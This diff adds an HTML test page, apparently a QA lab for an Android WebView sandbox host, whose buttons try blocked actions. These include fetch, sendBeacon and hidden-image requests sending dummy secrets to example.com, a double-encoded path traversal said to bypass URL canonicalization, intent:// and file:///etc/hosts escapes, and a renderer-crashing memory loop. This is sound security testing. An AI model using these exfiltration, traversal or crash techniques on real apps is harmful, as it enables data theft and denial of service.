@@ -1,0 +1,510 @@
+<!DOCTYPE html>
+<html lang="ko">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>SandboxHost QA Lab</title>
+  <style>
+    :root {
+      --bg: #0f172a;
+      --card: #1e293b;
+      --border: #334155;
+      --text: #f8fafc;
+      --muted: #94a3b8;
+      --primary: #6366f1;
+      --primary-hover: #4f46e5;
+      --danger: #ef4444;
+      --warn: #f59e0b;
+      --ok: #10b981;
+    }
+    * { box-sizing: border-box; }
+    body {
+      margin: 0;
+      padding: 16px;
+      font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
+      background: var(--bg);
+      color: var(--text);
+      line-height: 1.45;
+    }
+    h1 {
+      margin: 0 0 6px;
+      font-size: 20px;
+    }
+    h2 {
+      margin: 0 0 8px;
+      font-size: 15px;
+      color: #c7d2fe;
+    }
+    p.desc {
+      margin: 0 0 12px;
+      font-size: 13px;
+      color: var(--muted);
+    }
+    .meta-bar {
+      display: flex;
+      flex-wrap: wrap;
+      gap: 6px;
+      margin-bottom: 14px;
+    }
+    .pill {
+      display: inline-block;
+      padding: 4px 8px;
+      border-radius: 999px;
+      font-size: 11px;
+      font-weight: 600;
+      background: #312e81;
+      color: #e0e7ff;
+      word-break: break-all;
+    }
+    .pill.ok { background: #064e3b; color: #a7f3d0; }
+    .pill.bad { background: #7f1d1d; color: #fecaca; }
+    .card {
+      background: var(--card);
+      border: 1px solid var(--border);
+      border-radius: 12px;
+      padding: 14px;
+      margin-bottom: 14px;
+    }
+    .btn-grid {
+      display: grid;
+      grid-template-columns: repeat(2, minmax(0, 1fr));
+      gap: 8px;
+    }
+    .btn-row {
+      display: flex;
+      gap: 8px;
+      flex-wrap: wrap;
+    }
+    button {
+      appearance: none;
+      border: 0;
+      border-radius: 8px;
+      padding: 10px 12px;
+      font-size: 13px;
+      font-weight: 600;
+      color: #ffffff;
+      background: var(--primary);
+      cursor: pointer;
+    }
+    button:active { opacity: 0.85; }
+    button.warn { background: #b45309; }
+    button.danger { background: var(--danger); }
+    button.secondary { background: #475569; }
+    button.ok { background: #059669; }
+    label {
+      display: block;
+      font-size: 12px;
+      color: var(--muted);
+      margin-bottom: 4px;
+    }
+    input[type="text"] {
+      width: 100%;
+      padding: 10px 12px;
+      margin-bottom: 10px;
+      border-radius: 8px;
+      border: 1px solid #475569;
+      background: #0f172a;
+      color: var(--text);
+      font-size: 14px;
+    }
+    canvas {
+      width: 100%;
+      max-width: 360px;
+      height: auto;
+      display: block;
+      border-radius: 8px;
+      border: 1px solid #475569;
+      margin-bottom: 10px;
+      background: #020617;
+    }
+    pre#log {
+      margin: 0;
+      padding: 10px;
+      background: #020617;
+      border: 1px solid #334155;
+      border-radius: 8px;
+      color: #cbd5e1;
+      font-size: 11px;
+      max-height: 200px;
+      overflow: auto;
+      white-space: pre-wrap;
+      word-break: break-word;
+    }
+    .ime-echo {
+      font-size: 12px;
+      color: #a7f3d0;
+      margin-top: 4px;
+    }
+    .result-box {
+      margin-top: 10px;
+      padding: 10px;
+      border-radius: 8px;
+      background: #020617;
+      border: 1px solid #334155;
+      font-size: 12px;
+      color: #e2e8f0;
+      word-break: break-word;
+    }
+    .result-box.ok { border-color: var(--ok); color: #a7f3d0; }
+    .result-box.err { border-color: var(--danger); color: #fecaca; }
+  </style>
+</head>
+<body>
+  <h1>QA Lab (Mini-App A)</h1>
+  <div class="meta-bar">
+    <span class="pill" id="originPill">origin: ...</span>
+    <span class="pill" id="bridgePill">bridge: ...</span>
+  </div>
+
+  <!-- 1. Data Exfiltration -->
+  <section class="card">
+    <h2>1. 외부 유출 차단 검증</h2>
+    <p class="desc">CSP 및 shouldInterceptRequest로 외부 통신이 차단됩니다. 차단 후 우측 상단 <b>차단 N ▾</b> 배지를 눌러 상세 창을 확인하세요.</p>
+    <div class="btn-grid">
+      <button class="warn" id="btnFetch">외부 fetch 시도</button>
+      <button class="warn" id="btnBeacon">sendBeacon 시도</button>
+      <button class="warn" id="btnImg">숨김 img 유출</button>
+      <button class="warn" id="btnTraversal">Path Traversal (..)</button>
+    </div>
+  </section>
+
+  <!-- 2. Scheme Escape & Redirect -->
+  <section class="card">
+    <h2>2. 스킴 탈옥 &amp; 외부 리다이렉트 차단</h2>
+    <p class="desc">shouldOverrideUrlLoading에서 위험 스킴 및 외부 도메인 이동을 차단합니다.</p>
+    <div class="btn-grid">
+      <button class="warn" id="btnIntent">intent:// 탈옥</button>
+      <button class="warn" id="btnTel">tel: 스킴 시도</button>
+      <button class="warn" id="btnFile">file:// 접근 시도</button>
+      <button class="warn" id="btnRedirect">외부 리다이렉트</button>
+    </div>
+  </section>
+
+  <!-- 3. Isolated Storage & Toast -->
+  <section class="card">
+    <h2>3. 앱 격리 저장소 &amp; Toast 브릿지</h2>
+    <p class="desc">호스트가 <code>qa-lab</code> 네임스페이스를 강제 부여합니다. 저장 후 상단에서 <b>QA Lab B</b>로 전환해 교차 읽기 차단을 확인하세요.</p>
+    <label for="storageKey">Key</label>
+    <input type="text" id="storageKey" value="shared_secret" />
+    <label for="storageValue">Value</label>
+    <input type="text" id="storageValue" value="secret-owned-by-qa-lab-A" />
+    <div class="btn-row">
+      <button id="btnStorageSet">STORAGE_SET</button>
+      <button class="secondary" id="btnStorageGet">STORAGE_GET</button>
+      <button class="ok" id="btnToast">SHOW_TOAST</button>
+    </div>
+    <div class="result-box" id="storageResult">아직 STORAGE_SET / STORAGE_GET을 호출하지 않았습니다.</div>
+  </section>
+
+  <!-- 4. Canvas PNG -> MediaStore SAVE_IMAGE -->
+  <section class="card">
+    <h2>4. Canvas PNG 생성 &amp; 무권한 갤러리 저장</h2>
+    <p class="desc">Base64 PNG를 Android 10+ MediaStore(IS_PENDING)로 저장합니다.</p>
+    <canvas id="demoCanvas" width="360" height="160"></canvas>
+    <div class="btn-row">
+      <button class="secondary" id="btnRedraw">캔버스 다시 그리기</button>
+      <button class="ok" id="btnSaveImage">SAVE_IMAGE 호출</button>
+    </div>
+  </section>
+
+  <!-- 5. Renderer OOM Crash & Recovery -->
+  <section class="card">
+    <h2>5. 렌더러 메모리 폭주 &amp; 호스트 생존 검증</h2>
+    <p class="desc">대용량 ArrayBuffer 페이지를 반복 커밋해 WebView 렌더러만 크래시시킵니다. 호스트 앱이 생존하고 복구 오버레이가 떠야 합니다.</p>
+    <div class="btn-row">
+      <button class="danger" id="btnCrash">메모리 폭주 시작 (OOM Crash)</button>
+      <button class="secondary" id="btnStopCrash">폭주 중단</button>
+    </div>
+  </section>
+
+  <!-- Live Log -->
+  <section class="card">
+    <h2>실행 로그</h2>
+    <pre id="log"></pre>
+  </section>
+
+  <!-- 6. Bottom IME Edge-to-Edge Input -->
+  <section class="card">
+    <h2>6. 최하단 IME 키보드 가림 검증</h2>
+    <p class="desc">아래 입력창을 탭했을 때 소프트웨어 키보드에 가리지 않고 입력 영역이 보이는지 확인합니다.</p>
+    <label for="bottomImeInput">최하단 테스트 입력창</label>
+    <input type="text" id="bottomImeInput" placeholder="여기를 탭해 IME 리사이징을 확인하세요..." />
+    <div class="ime-echo" id="imeEcho">입력값: (없음)</div>
+  </section>
+
+  <script>
+    (function () {
+      const logEl = document.getElementById("log");
+      const originPill = document.getElementById("originPill");
+      const bridgePill = document.getElementById("bridgePill");
+      const pendingRequests = new Map();
+      let reqCounter = 0;
+
+      function appendLog(tag, message) {
+        const now = new Date().toTimeString().slice(0, 8);
+        const line = `[${now}] [${tag}] ${message}\n`;
+        logEl.textContent = line + logEl.textContent;
+      }
+
+      originPill.textContent = `origin: ${window.location.origin}`;
+      originPill.classList.add(window.location.origin === "https://qa-lab.sandboxhost.local" ? "ok" : "bad");
+
+      const hasBridge = typeof window.SandboxHostBridge !== "undefined";
+      bridgePill.textContent = hasBridge ? "bridge: SandboxHostBridge OK" : "bridge: MISSING";
+      bridgePill.classList.add(hasBridge ? "ok" : "bad");
+
+      if (hasBridge) {
+        window.SandboxHostBridge.onmessage = function (event) {
+          try {
+            const reply = JSON.parse(event.data);
+            appendLog("REPLY", JSON.stringify(reply));
+            const resolver = pendingRequests.get(reply.requestId);
+            if (resolver) {
+              pendingRequests.delete(reply.requestId);
+              resolver(reply);
+            }
+          } catch (err) {
+            appendLog("REPLY_ERR", String(err));
+          }
+        };
+      }
+
+      function invokeCapability(action, payload) {
+        return new Promise((resolve, reject) => {
+          if (typeof window.SandboxHostBridge === "undefined") {
+            reject(new Error("SandboxHostBridge is not attached"));
+            return;
+          }
+          const requestId = `qa-lab-${Date.now()}-${++reqCounter}`;
+          pendingRequests.set(requestId, resolve);
+          const envelope = JSON.stringify({ requestId, action, payload });
+          appendLog("BRIDGE", `-> ${action} (${requestId})`);
+          window.SandboxHostBridge.postMessage(envelope);
+        });
+      }
+
+      // 1. Exfiltration attempts
+      document.getElementById("btnFetch").addEventListener("click", async () => {
+        appendLog("EXFIL", "fetch('https://example.com/exfil') 시도");
+        try {
+          const res = await fetch("https://example.com/exfil", { method: "POST", body: "leak=1" });
+          appendLog("EXFIL_RES", `status=${res.status}`);
+        } catch (err) {
+          appendLog("BLOCKED", `fetch 차단됨: ${err.message || err}`);
+        }
+      });
+
+      document.getElementById("btnBeacon").addEventListener("click", () => {
+        appendLog("EXFIL", "navigator.sendBeacon('https://example.com/beacon') 시도");
+        try {
+          const queued = navigator.sendBeacon("https://example.com/beacon", "secret=beacon");
+          appendLog("EXFIL_RES", `sendBeacon returned=${queued}`);
+        } catch (err) {
+          appendLog("BLOCKED", `sendBeacon 예외: ${err.message || err}`);
+        }
+      });
+
+      document.getElementById("btnImg").addEventListener("click", () => {
+        const url = `https://example.com/pixel.png?ts=${Date.now()}`;
+        appendLog("EXFIL", `숨김 <img> 로드 시도: ${url}`);
+        const img = new Image();
+        img.style.display = "none";
+        img.onload = () => appendLog("EXFIL_WARN", "이미지가 로드됨 (예상치 못함)");
+        img.onerror = () => {
+          appendLog("BLOCKED", "숨김 <img> 외부 요청 차단됨");
+          img.remove();
+        };
+        img.src = url;
+        document.body.appendChild(img);
+      });
+
+      document.getElementById("btnTraversal").addEventListener("click", () => {
+        // %252e%252e bypasses Chromium GURL canonicalization and directly hits SandboxPolicy traversal guard
+        const target = "https://qa-lab.sandboxhost.local/%252e%252e/qa-lab-b/index.html";
+        appendLog("TRAVERSAL", `Path Traversal 이동 시도: ${target}`);
+        window.location.href = target;
+      });
+
+      // 2. Scheme escapes & external redirect
+      document.getElementById("btnIntent").addEventListener("click", () => {
+        const target = "intent://settings#Intent;scheme=android-app;end";
+        appendLog("SCHEME", `intent:// 시도: ${target}`);
+        window.location.href = target;
+      });
+
+      document.getElementById("btnTel").addEventListener("click", () => {
+        const target = "tel:01012345678";
+        appendLog("SCHEME", `tel: 시도: ${target}`);
+        window.location.href = target;
+      });
+
+      document.getElementById("btnFile").addEventListener("click", () => {
+        const target = "file:///etc/hosts";
+        appendLog("SCHEME", `file:// 시도: ${target}`);
+        window.location.href = target;
+      });
+
+      document.getElementById("btnRedirect").addEventListener("click", () => {
+        const target = "https://example.com/";
+        appendLog("REDIRECT", `외부 URL 이동 시도: ${target}`);
+        window.location.href = target;
+      });
+
+      // 3. Isolated Storage & Toast
+      const storageResultEl = document.getElementById("storageResult");
+      function setStorageResult(text, status) {
+        storageResultEl.textContent = text;
+        storageResultEl.classList.remove("ok", "err");
+        if (status) storageResultEl.classList.add(status);
+      }
+
+      document.getElementById("btnStorageSet").addEventListener("click", async () => {
+        const key = document.getElementById("storageKey").value;
+        const value = document.getElementById("storageValue").value;
+        try {
+          const reply = await invokeCapability("STORAGE_SET", { key, value });
+          if (reply.ok) {
+            setStorageResult(`저장 완료 (qa-lab 전용): ${key} = "${value}"`, "ok");
+          } else {
+            setStorageResult(
+              `저장 실패 [${reply.error?.code || "ERR"}]: ${reply.error?.message || "unknown"}`,
+              "err",
+            );
+          }
+        } catch (err) {
+          setStorageResult(`브릿지 오류: ${err}`, "err");
+          appendLog("ERR", String(err));
+        }
+      });
+
+      document.getElementById("btnStorageGet").addEventListener("click", async () => {
+        const key = document.getElementById("storageKey").value;
+        try {
+          const reply = await invokeCapability("STORAGE_GET", { key });
+          if (reply.ok && reply.data) {
+            if (reply.data.found) {
+              setStorageResult(`조회 성공 (qa-lab 전용): ${key} = "${reply.data.value}"`, "ok");
+            } else {
+              setStorageResult(`조회 결과: '${key}' 키가 저장되어 있지 않습니다 (found=false, value=null).`, null);
+            }
+          } else {
+            setStorageResult(
+              `조회 실패 [${reply.error?.code || "ERR"}]: ${reply.error?.message || "unknown"}`,
+              "err",
+            );
+          }
+        } catch (err) {
+          setStorageResult(`브릿지 오류: ${err}`, "err");
+          appendLog("ERR", String(err));
+        }
+      });
+
+      document.getElementById("btnToast").addEventListener("click", async () => {
+        try {
+          await invokeCapability("SHOW_TOAST", {
+            message: "QA Lab에서 WebMessageBridge Toast 호출 성공!",
+          });
+        } catch (err) {
+          appendLog("ERR", String(err));
+        }
+      });
+
+      // 4. Canvas PNG & SAVE_IMAGE
+      const canvas = document.getElementById("demoCanvas");
+      const ctx = canvas.getContext("2d");
+
+      function drawDemoCanvas() {
+        const grad = ctx.createLinearGradient(0, 0, canvas.width, canvas.height);
+        grad.addColorStop(0, "#1d4ed8");
+        grad.addColorStop(0.5, "#6d28d9");
+        grad.addColorStop(1, "#0f766e");
+        ctx.fillStyle = grad;
+        ctx.fillRect(0, 0, canvas.width, canvas.height);
+
+        ctx.fillStyle = "rgba(255,255,255,0.12)";
+        ctx.beginPath();
+        ctx.arc(300, 40, 64, 0, Math.PI * 2);
+        ctx.fill();
+
+        ctx.fillStyle = "#ffffff";
+        ctx.font = "bold 20px sans-serif";
+        ctx.fillText("SandboxHost QA Lab", 20, 48);
+
+        ctx.fillStyle = "#e0e7ff";
+        ctx.font = "13px monospace";
+        ctx.fillText(window.location.origin, 20, 82);
+        ctx.fillText(`Generated: ${new Date().toISOString()}`, 20, 110);
+        ctx.fillText("Saved via MediaStore (IS_PENDING)", 20, 136);
+      }
+
+      drawDemoCanvas();
+      document.getElementById("btnRedraw").addEventListener("click", () => {
+        drawDemoCanvas();
+        appendLog("CANVAS", "새 PNG 패턴을 그렸습니다.");
+      });
+
+      document.getElementById("btnSaveImage").addEventListener("click", async () => {
+        try {
+          const dataUrl = canvas.toDataURL("image/png");
+          const fileName = `qa_lab_${Date.now()}.png`;
+          const reply = await invokeCapability("SAVE_IMAGE", {
+            base64: dataUrl,
+            fileName,
+          });
+          if (reply.ok) {
+            await invokeCapability("SHOW_TOAST", {
+              message: `갤러리 저장 완료: ${reply.data.displayName}`,
+            });
+          }
+        } catch (err) {
+          appendLog("ERR", String(err));
+        }
+      });
+
+      // 5. Renderer OOM Crash stress test
+      let crashTimer = null;
+      window.__oomLeakPool = [];
+
+      document.getElementById("btnCrash").addEventListener("click", () => {
+        if (crashTimer !== null) return;
+        let allocatedMb = 0;
+        appendLog("CRASH", "대용량 ArrayBuffer 반복 할당 시작 (32MB/tick)...");
+        crashTimer = setInterval(() => {
+          try {
+            const chunkBytes = 32 * 1024 * 1024;
+            const buffer = new ArrayBuffer(chunkBytes);
+            const view = new Uint8Array(buffer);
+            // Touch one byte per 4KB page so Linux commits physical RSS pages.
+            for (let i = 0; i < view.length; i += 4096) {
+              view[i] = (allocatedMb + i) & 0xff;
+            }
+            window.__oomLeakPool.push(buffer);
+            allocatedMb += 32;
+            appendLog("CRASH", `누적 할당: ${allocatedMb} MB`);
+          } catch (err) {
+            appendLog("CRASH_ALLOC_ERR", `JS 할당 한계 도달(${allocatedMb} MB): ${err}`);
+          }
+        }, 25);
+      });
+
+      document.getElementById("btnStopCrash").addEventListener("click", () => {
+        if (crashTimer !== null) {
+          clearInterval(crashTimer);
+          crashTimer = null;
+          window.__oomLeakPool = [];
+          appendLog("CRASH", "메모리 할당 중단 및 참조 해제");
+        }
+      });
+
+      // 6. Bottom IME input echo
+      const bottomInput = document.getElementById("bottomImeInput");
+      const imeEcho = document.getElementById("imeEcho");
+      bottomInput.addEventListener("input", () => {
+        imeEcho.textContent = `입력값: ${bottomInput.value || "(없음)"}`;
+      });
+
+      appendLog("INIT", `QA Lab 준비 완료 (${window.location.origin})`);
+    })();
+  </script>
+</body>
+</html>
